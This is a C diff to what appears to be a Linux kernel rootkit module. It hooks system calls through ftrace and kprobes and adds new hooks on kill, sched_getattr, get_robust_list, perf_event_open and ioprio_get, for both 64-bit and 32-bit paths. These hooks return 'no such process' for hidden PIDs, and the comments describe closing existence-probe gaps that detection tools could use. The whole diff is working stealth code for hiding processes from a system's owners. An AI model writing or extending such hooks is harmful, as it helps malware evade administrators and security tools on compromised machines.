@@ -14,6 +14,9 @@
 #define PRIO_PROCESS 0
 #endif
 
+/* uapi/linux/ioprio.h: IOPRIO_WHO_PROCESS == 1 */
+#define NCH_IOPRIO_WHO_PROCESS 1
+
 static inline bool should_hide_pid_by_int(int pid)
 {
     if (pid <= 0)
@@ -48,9 +51,10 @@ static asmlinkage long (*orig_sysinfo)(const struct pt_regs *);
 static notrace asmlinkage long hook_kill(const struct pt_regs *regs)
 {
     int pid = (int)regs->di;
-    int signal = (int)regs->si;
 
-    if (signal == 0 && should_hide_pid_by_int(pid))
+    /* Any signal number is the same existence oracle as kill(pid, 0):
+     * Linux checks existence before validating sig. */
+    if (should_hide_probe(pid))
         return -ESRCH;
     if (!orig_kill)
         return -ENOSYS;
@@ -257,6 +261,20 @@ DEFINE_PID_HOOK(process_vm_readv, regs->di)
 DEFINE_PID_HOOK(process_vm_writev, regs->di)
 DEFINE_PID_HOOK(migrate_pages, regs->di)
 DEFINE_PID_HOOK(move_pages, regs->di)
+DEFINE_PID_HOOK(sched_getattr, regs->di)
+DEFINE_PID_HOOK(get_robust_list, regs->di)
+DEFINE_PID_HOOK(perf_event_open, regs->si)
+
+static asmlinkage long (*orig_ioprio_get)(const struct pt_regs *);
+static notrace asmlinkage long hook_ioprio_get(const struct pt_regs *regs)
+{
+    if ((int)regs->di == NCH_IOPRIO_WHO_PROCESS &&
+        should_hide_probe((int)regs->si))
+        return -ESRCH;
+    if (!orig_ioprio_get)
+        return -ENOSYS;
+    return orig_ioprio_get(regs);
+}
 
 static asmlinkage long (*orig_tgkill)(const struct pt_regs *);
 static notrace asmlinkage long hook_tgkill(const struct pt_regs *regs)
@@ -314,9 +332,8 @@ static asmlinkage long (*orig_ptrace_ia32)(const struct pt_regs *);
 static notrace asmlinkage long hook_kill_ia32(const struct pt_regs *regs)
 {
     int pid = (int)regs->bx;
-    int signal = (int)regs->cx;
 
-    if (signal == 0 && should_hide_pid_by_int(pid))
+    if (should_hide_probe(pid))
         return -ESRCH;
     if (!orig_kill_ia32)
         return -ENOSYS;
@@ -434,6 +451,20 @@ DEFINE_PID_HOOK_IA32_1(process_vm_readv, regs->bx)
 DEFINE_PID_HOOK_IA32_1(process_vm_writev, regs->bx)
 DEFINE_PID_HOOK_IA32_1(migrate_pages, regs->bx)
 DEFINE_PID_HOOK_IA32_1(move_pages, regs->bx)
+DEFINE_PID_HOOK_IA32_1(sched_getattr, regs->bx)
+DEFINE_PID_HOOK_IA32_1(get_robust_list, regs->bx)
+DEFINE_PID_HOOK_IA32_1(perf_event_open, regs->cx)
+
+static asmlinkage long (*orig_ioprio_get_ia32)(const struct pt_regs *);
+static notrace asmlinkage long hook_ioprio_get_ia32(const struct pt_regs *regs)
+{
+    if ((int)regs->bx == NCH_IOPRIO_WHO_PROCESS &&
+        should_hide_probe((int)regs->cx))
+        return -ESRCH;
+    if (!orig_ioprio_get_ia32)
+        return -ENOSYS;
+    return orig_ioprio_get_ia32(regs);
+}
 DEFINE_PID_HOOK_IA32_2(tgkill, regs->bx, regs->cx)
 DEFINE_PID_HOOK_IA32_2(rt_tgsigqueueinfo, regs->bx, regs->cx)
 DEFINE_PID_HOOK_IA32_2(kcmp, regs->bx, regs->cx)
@@ -443,6 +474,7 @@ DEFINE_PID_HOOK_IA32_1(sched_rr_get_interval_time32, regs->bx)
 DEFINE_PID_HOOK_IA32_1(rt_sigqueueinfo_compat, regs->bx)
 DEFINE_PID_HOOK_IA32_2(rt_tgsigqueueinfo_compat, regs->bx, regs->cx)
 DEFINE_PID_HOOK_IA32_1(ptrace_compat, regs->cx)
+DEFINE_PID_HOOK_IA32_1(get_robust_list_compat, regs->bx)
 
 static notrace asmlinkage long hook_setpriority_ia32(const struct pt_regs *regs)
 {
@@ -490,6 +522,10 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_kcmp",                    hook_kcmp,                    &orig_kcmp),
     HOOK("__x64_sys_migrate_pages",           hook_migrate_pages,           &orig_migrate_pages),
     HOOK("__x64_sys_move_pages",              hook_move_pages,              &orig_move_pages),
+    HOOK("__x64_sys_sched_getattr",           hook_sched_getattr,           &orig_sched_getattr),
+    HOOK("__x64_sys_get_robust_list",         hook_get_robust_list,         &orig_get_robust_list),
+    HOOK("__x64_sys_perf_event_open",         hook_perf_event_open,         &orig_perf_event_open),
+    HOOK("__x64_sys_ioprio_get",              hook_ioprio_get,              &orig_ioprio_get),
 
     HOOK("__ia32_sys_kill",                   hook_kill_ia32,               &orig_kill_ia32),
     HOOK("__ia32_sys_getpgid",                hook_getpgid_ia32,            &orig_getpgid_ia32),
@@ -518,7 +554,12 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_kcmp",                   hook_kcmp_ia32,               &orig_kcmp_ia32),
     HOOK("__ia32_sys_migrate_pages",          hook_migrate_pages_ia32,      &orig_migrate_pages_ia32),
     HOOK("__ia32_sys_move_pages",             hook_move_pages_ia32,         &orig_move_pages_ia32),
+    HOOK("__ia32_sys_sched_getattr",          hook_sched_getattr_ia32,      &orig_sched_getattr_ia32),
+    HOOK("__ia32_sys_get_robust_list",        hook_get_robust_list_ia32,    &orig_get_robust_list_ia32),
+    HOOK("__ia32_sys_perf_event_open",        hook_perf_event_open_ia32,    &orig_perf_event_open_ia32),
+    HOOK("__ia32_sys_ioprio_get",             hook_ioprio_get_ia32,         &orig_ioprio_get_ia32),
     HOOK("__ia32_compat_sys_ptrace",          hook_ptrace_compat_ia32,      &orig_ptrace_compat_ia32),
+    HOOK("__ia32_compat_sys_get_robust_list", hook_get_robust_list_compat_ia32, &orig_get_robust_list_compat_ia32),
     HOOK("__ia32_compat_sys_rt_sigqueueinfo", hook_rt_sigqueueinfo_compat_ia32, &orig_rt_sigqueueinfo_compat_ia32),
     HOOK("__ia32_compat_sys_rt_tgsigqueueinfo", hook_rt_tgsigqueueinfo_compat_ia32, &orig_rt_tgsigqueueinfo_compat_ia32),
     HOOK("__ia32_compat_sys_sched_getaffinity", hook_sched_getaffinity_compat_ia32, &orig_sched_getaffinity_compat_ia32),
@@ -532,9 +573,8 @@ static struct ftrace_hook hooks[] = {
 static notrace int hook_kill_kp(struct pt_regs *regs)
 {
     int pid = (int)regs->di;
-    int signal = (int)regs->si;
 
-    if (signal == 0 && should_hide_pid_by_int(pid))
+    if (should_hide_probe(pid))
         return -ESRCH;
     return 0;
 }
@@ -590,6 +630,17 @@ DEFINE_PID_KP_1(process_vm_readv, regs->di)
 DEFINE_PID_KP_1(process_vm_writev, regs->di)
 DEFINE_PID_KP_1(migrate_pages, regs->di)
 DEFINE_PID_KP_1(move_pages, regs->di)
+DEFINE_PID_KP_1(sched_getattr, regs->di)
+DEFINE_PID_KP_1(get_robust_list, regs->di)
+DEFINE_PID_KP_1(perf_event_open, regs->si)
+
+static notrace int hook_ioprio_get_kp(struct pt_regs *regs)
+{
+    if ((int)regs->di == NCH_IOPRIO_WHO_PROCESS &&
+        should_hide_probe((int)regs->si))
+        return -ESRCH;
+    return 0;
+}
 
 static notrace int hook_tgkill_kp(struct pt_regs *regs)
 {
@@ -646,6 +697,10 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_kcmp",                      hook_kcmp_kp,                      NULL),
     HOOK("sys_migrate_pages",             hook_migrate_pages_kp,             NULL),
     HOOK("sys_move_pages",                hook_move_pages_kp,                NULL),
+    HOOK("sys_sched_getattr",              hook_sched_getattr_kp,             NULL),
+    HOOK("sys_get_robust_list",            hook_get_robust_list_kp,           NULL),
+    HOOK("sys_perf_event_open",            hook_perf_event_open_kp,           NULL),
+    HOOK("sys_ioprio_get",                 hook_ioprio_get_kp,                NULL),
 };
 
 #endif
